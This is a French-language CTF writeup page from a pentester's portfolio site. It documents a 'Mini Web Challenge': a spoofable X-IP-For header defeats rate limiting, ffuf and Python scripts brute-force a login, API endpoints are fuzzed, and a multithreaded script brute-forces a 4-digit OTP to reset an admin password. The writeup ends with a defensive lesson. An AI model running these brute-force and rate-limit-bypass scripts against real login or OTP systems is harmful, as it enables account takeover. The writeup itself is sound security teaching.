@@ -1,0 +1,245 @@
+<!doctype html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Mini Web Challenge — 0dyss3y</title>
+<meta name="description" content="Writeup CTF Web : contournement de rate-limiting via en-tête IP falsifiable, bruteforce de mot de passe et d'OTP 4 chiffres jusqu'au panneau admin caché, par 0dyss3y (Shadowalker).">
+<link rel="canonical" href="https://einstein306.github.io/0dyss3y-site/writeups/ctf/mini-web-challenge.html">
+<link rel="alternate" hreflang="fr" href="https://einstein306.github.io/0dyss3y-site/writeups/ctf/mini-web-challenge.html">
+<link rel="alternate" hreflang="en" href="https://einstein306.github.io/0dyss3y-site/en/writeups/ctf/mini-web-challenge.html">
+<link rel="alternate" hreflang="x-default" href="https://einstein306.github.io/0dyss3y-site/writeups/ctf/mini-web-challenge.html">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Mini Web Challenge — 0dyss3y">
+<meta property="og:description" content="Web : bruteforce de mot de passe et d'OTP via contournement de rate-limiting par en-tête IP falsifiable.">
+<meta property="og:url" content="https://einstein306.github.io/0dyss3y-site/writeups/ctf/mini-web-challenge.html">
+<meta property="og:image" content="../../assets/img/og-image.png">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" type="image/svg+xml" href="../../assets/img/favicon.svg">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../../assets/css/tokens.css">
+<link rel="stylesheet" href="../../assets/css/base.css">
+<link rel="stylesheet" href="../../assets/css/components.css">
+</head>
+<body>
+<a class="skip-link" href="#contenu">Aller au contenu</a>
+<div class="reading-progress" aria-hidden="true"></div>
+<div class="mobile-header">
+  <a href="../../index.html" class="identity-handle mono">0dyss3y</a>
+  <div style="display:flex; gap:.5rem;">
+    <button class="icon-btn" type="button" data-theme-toggle aria-pressed="false" aria-label="Changer de thème">◐</button>
+    <button class="hamburger" type="button" data-menu-toggle aria-expanded="false" aria-controls="sidebar" aria-label="Ouvrir le menu"><span></span><span></span><span></span></button>
+  </div>
+</div>
+<div class="layout">
+  <aside class="sidebar" id="sidebar">
+    <div class="identity">
+      <div class="identity-initials" aria-hidden="true">JK</div>
+      <div class="identity-handle mono">0dyss3y</div>
+      <div class="identity-name">Joël Ekoué Kouvahe</div>
+      <div class="identity-title">Pentester AD &amp; réseau · Analyste SOC · Formateur en cybersécurité</div>
+    </div>
+    <div class="identity-links">
+      <a href="https://github.com/Einstein306" target="_blank" rel="noopener">↗ GitHub</a>
+      <a href="https://www.linkedin.com/in/joël-ekoue-kouvahe-562a71261" target="_blank" rel="noopener">↗ LinkedIn</a>
+      <a href="mailto:kouvahejoel4@gmail.com">✉ kouvahejoel4@gmail.com</a>
+    </div>
+    <div class="tag-row" aria-label="Domaines couverts">
+      <span class="tag" data-type="infra">AD</span><span class="tag" data-type="offensif">PENTEST</span>
+      <span class="tag" data-type="defensif">SIEM</span><span class="tag" data-type="infra">NETWORK</span>
+      <span class="tag" data-type="offensif">WEB</span><span class="tag" data-type="infra">CTF</span>
+    </div>
+    <nav class="main-nav" aria-label="Navigation principale">
+      <a href="../../index.html">Accueil</a>
+      <a href="../../projets.html">Projets</a>
+      <a href="../../writeups.html" aria-current="page">Writeups</a>
+      <a href="../../parcours.html">Parcours</a>
+      <a href="../../certifications.html">Certifications</a>
+      <a href="../../a-propos.html">À propos</a>
+    </nav>
+    <a class="btn btn-block" href="#" aria-disabled="true" title="CV bientôt disponible">↓ Télécharger mon CV</a>
+    <div class="sidebar-foot">
+      <div class="lang-switch" role="group" aria-label="Langue">
+        <a class="icon-btn is-active" href="mini-web-challenge.html" data-lang-link="fr" aria-current="true">FR</a>
+        <a class="icon-btn" href="../../en/writeups/ctf/mini-web-challenge.html" data-lang-link="en">EN</a>
+      </div>
+    </div>
+  </aside>
+
+  <main class="content" id="contenu">
+    <div class="container">
+      <nav class="breadcrumb" aria-label="Fil d'Ariane"><a href="../../writeups.html#ctf">Writeups</a> / CTF / Mini Web Challenge</nav>
+      <header>
+        <div class="card-meta">
+          <span class="tag" data-type="offensif">WEB</span>
+          <span>CTF Web</span><span>·</span><span>Auteur : Shadowalker</span>
+        </div>
+        <h1>Mini Web Challenge</h1>
+        <p class="lede">Un panneau d'administration caché derrière un formulaire de connexion classique, protégé par un rate-limiting qui ne regarde que l'en-tête HTTP qu'on lui donne — jusqu'au bout de la chaîne, un code OTP à 4 chiffres tombe au même piège.</p>
+      </header>
+
+      <h2>Contexte &amp; énoncé</h2>
+      <p>L'énoncé pose un site web sur lequel il faut réussir à se connecter pour obtenir le flag. Aucun compte n'est fourni au départ : il faut le trouver.</p>
+
+      <h2>Reconnaissance</h2>
+      <p>Premier réflexe : inspecter le code source de la page de connexion. Un commentaire laissé par le développeur mentionne une mise à jour sur une page <code>/security-update</code>. En s'y rendant, on tombe sur une note qui admet, presque explicitement, qu'une vulnérabilité a été laissée volontairement dans la requête de connexion : il serait possible d'ajouter un en-tête <code>X-IP-For: &lt;votre IP&gt;</code>.</p>
+      <p>Avant de tester l'hypothèse, un passage par Burp Suite permet d'observer la requête de login telle qu'elle est envoyée normalement, pour savoir exactement quoi modifier.</p>
+
+      <h2>Démarche</h2>
+      <h3>Bruteforce du couple identifiant/mot de passe</h3>
+      <p>Deux dictionnaires sont fournis : <code>usernames.txt</code> et <code>passwords.txt</code>. Premier essai avec <code>ffuf</code>, en injectant l'en-tête suspect avec la valeur <code>127.0.0.1</code> — le serveur a de bonnes chances d'interpréter cette adresse comme un accès local, donc « de confiance » :</p>
+      <pre><code>ffuf -w usernames.txt:USER -w passwords.txt:PASS \
+     -u http://62.171.167.55:5000/login \
+     -X POST \
+     -H "Content-Type: application/x-www-form-urlencoded" \
+     -H "X-IP-For: 127.0.0.1" \
+     -d "username=USER&amp;password=PASS" \
+     -t 40</code></pre>
+      <p>Résultat frustrant à première vue : toutes les combinaisons renvoient un <code>200 OK</code>, ce qui ressemble à du bruit de fond. Mais un détail distingue deux lignes du reste : une taille de réponse de <code>7500</code> octets au lieu des <code>7491</code> habituels, et ces deux lignes ont un seul point commun : l'identifiant <code>devrootkali</code>. En testant ce nom seul, le message d'erreur change de nature — il passe de « nom d'utilisateur incorrect » à <em>« Trop de tentatives. Réessayer dans 10 minutes. »</em> Cette différence de comportement confirme que <code>devrootkali</code> est un identifiant valide.</p>
+      <p><code>ffuf</code> seul ne suffit plus pour la suite : le rate-limiting se déclenche trop vite sur un identifiant valide. Un script Python prend le relais, avec trois idées : générer une IP source aléatoire à chaque tentative pour contourner la limitation par adresse, charger la wordlist de mots de passe, et introduire de petits délais pour absorber les erreurs réseau liées au rythme des requêtes.</p>
+      <pre><code>import requests
+import random
+import time
+
+target = "http://62.171.167.55:5000/login"
+username = "devrootkali"
+
+with open("passwords.txt") as f:
+    passwords = f.read().splitlines()
+
+def try_login(username, password, fake_ip, retries=3):
+    for attempt in range(retries):
+        try:
+            r = requests.post(target, data={
+                "username": username,
+                "password": password
+            }, headers={
+                "X-IP-For": fake_ip,
+                "Content-Type": "application/x-www-form-urlencoded"
+            }, allow_redirects=False, timeout=10)
+            return r
+        except requests.exceptions.ConnectionError:
+            print(f"  [!] Connection reset, attente 3s... (tentative {attempt+1}/{retries})")
+            time.sleep(3)
+    return None
+
+for i, pwd in enumerate(passwords):
+    fake_ip = f"10.{random.randint(1,254)}.{random.randint(0,255)}.{random.randint(1,254)}"
+
+    r = try_login(username, pwd, fake_ip)
+
+    if r is None:
+        print(f"[!] Échec total sur {pwd}, on continue...")
+        time.sleep(5)
+        continue
+
+    if r.status_code == 302:
+        print(f"\n[+] SUCCÈS! username={username} password={pwd}")
+        print(f"[+] Cookie: {r.headers.get('Set-Cookie')}")
+        break
+    elif "incorrect" in r.text or "Mot de passe" in r.text:
+        print(f"[-] {pwd}")
+    elif "existe pas" in r.text:
+        print(f"[!] Username invalide ?")
+        break
+    elif "trop" in r.text.lower():
+        print(f"[!] Rate limit sur {fake_ip}, pause 2s...")
+        time.sleep(2)
+
+    time.sleep(0.3)</code></pre>
+      <p>Le script finit par matcher un mot de passe, et la connexion fonctionne — mais le dashboard obtenu ne contient rien qui ressemble à un flag, ni dans le code source de la page.</p>
+
+      <h3>Énumération de l'API et découverte du panneau caché</h3>
+      <p>Avec la session désormais valide, un fuzzing des endpoints de l'API s'impose :</p>
+      <pre><code>ffuf -w /usr/share/wordlists/dirb/common.txt \
+     -u http://62.171.167.55:5000/api/FUZZ \
+     -H "Cookie: session=&lt;session_id&gt;" \
+     -mc 200,302 \
+     -t 50</code></pre>
+      <p>Deux chemins intéressants ressortent. <code>/info</code> expose des informations sur le compte admin ainsi qu'un second endpoint, <code>/_hidden_panel_admin</code>, qui ressemble fortement à la cible recherchée. Il mène à un formulaire de connexion distinct, sans identifiants connus — direction l'option « mot de passe oublié ». En renseignant l'email associé, le serveur demande un code OTP à 4 chiffres.</p>
+
+      <h3>Bruteforce de l'OTP</h3>
+      <p>Un espace de 10 000 valeurs possibles (0000 à 9999) et un rate-limiting déjà contourné via le même en-tête IP falsifiable : la voie est ouverte pour un bruteforce multithread, en réutilisant le cookie de session obtenu après le login admin.</p>
+      <pre><code>#!/usr/bin/python3
+import requests
+import random
+from concurrent.futures import ThreadPoolExecutor, as_completed
+import threading
+import sys
+from colorama import Fore, Style, init
+
+init(autoreset=True)
+
+target_ip = "62.171.167.55"
+target_port = "5000"
+session_cookie = "&lt;session_id&gt;"
+
+url = f"http://{target_ip}:{target_port}/_hidden_panel_admin/validate_otp"
+
+otp_succes = ""
+found = threading.Event()
+output_lock = threading.Lock()
+
+def send_otp(otp):
+    global otp_succes
+    if found.is_set():
+        return
+
+    # Bypass de rate-limiting via IP aléatoire
+    fake_ip = f"{random.randint(1,254)}.{random.randint(0,255)}.{random.randint(0,255)}.{random.randint(1,254)}"
+
+    headers = {
+        "X-IP-For": fake_ip,
+        "X-Forwarded-For": fake_ip,
+        "Cookie": f"session={session_cookie}",
+        "User-Agent": "Mozilla/5.0 (X11; Linux x86_64; rv:109.0) Gecko/20100101 Firefox/115.0"
+    }
+
+    data = {"otp": otp}
+
+    try:
+        response = requests.post(url, data=data, headers=headers, timeout=5, allow_redirects=False)
+
+        if response.status_code == 302 or ("incorrect" not in response.text.lower()):
+            with output_lock:
+                print(f"\n{Fore.GREEN} [SUCCESS]{Style.RESET_ALL} OTP valide trouvé : {Fore.YELLOW}{otp}{Style.RESET_ALL}")
+                otp_succes = otp
+            found.set()
+        else:
+            with output_lock:
+                sys.stdout.write(f"\r{Fore.LIGHTBLACK_EX}[IP: {fake_ip}]{Style.RESET_ALL}  Code {Fore.RED}{otp}{Style.RESET_ALL} incorrect")
+                sys.stdout.flush()
+    except Exception:
+        pass
+
+otps = [f"{i:04d}" for i in range(10000)]
+random.shuffle(otps)
+
+with ThreadPoolExecutor(max_workers=100) as executor:
+    futures = [executor.submit(send_otp, otp) for otp in otps]
+    for future in as_completed(futures):
+        if found.is_set():
+            break</code></pre>
+      <p>Le script finit par isoler un code OTP valide. Une fois validé sur le formulaire, il devient possible de redéfinir le mot de passe du compte admin, puis de se connecter sur le panneau caché avec les nouveaux identifiants.</p>
+
+      <h2>Solution</h2>
+      <p>Connexion réussie sur <code>/_hidden_panel_admin</code> avec le mot de passe réinitialisé via l'OTP forcé — le flag s'affiche enfin.</p>
+      <p class="flag-masked">Flag : CTF{••••••••••••••••••••••••••••}</p>
+
+      <h2>Ce que j'en retiens</h2>
+      <p>Toute la chaîne d'exploitation repose sur un seul défaut : un en-tête HTTP entièrement contrôlé par le client (<code>X-IP-For</code>) utilisé comme source de vérité pour décider qui est « de confiance » et qui est rate-limité. Ce même défaut casse successivement le rate-limiting du login, celui de l'énumération d'identifiant, puis celui de la validation OTP — un OTP à 4 chiffres n'est une protection sérieuse que si le nombre de tentatives est réellement borné côté serveur, indépendamment de ce que le client prétend être.</p>
+
+      <h2>Outils utilisés</h2>
+      <p>Burp Suite, <code>ffuf</code>, Python (<code>requests</code>, <code>concurrent.futures</code>, <code>colorama</code>).</p>
+
+      <p class="signoff">C'était Shadowalker…</p>
+    </div>
+    <footer class="site-footer"><div class="container"><nav class="footer-nav" aria-label="Navigation secondaire"><a href="../../articles.html">Articles</a></nav>
+      <p>© 2026 Joël Ekoué Kouvahe (0dyss3y).</p></div></footer>
+  </main>
+</div>
+<script src="../../assets/js/main.js"></script>
+</body>
+</html>
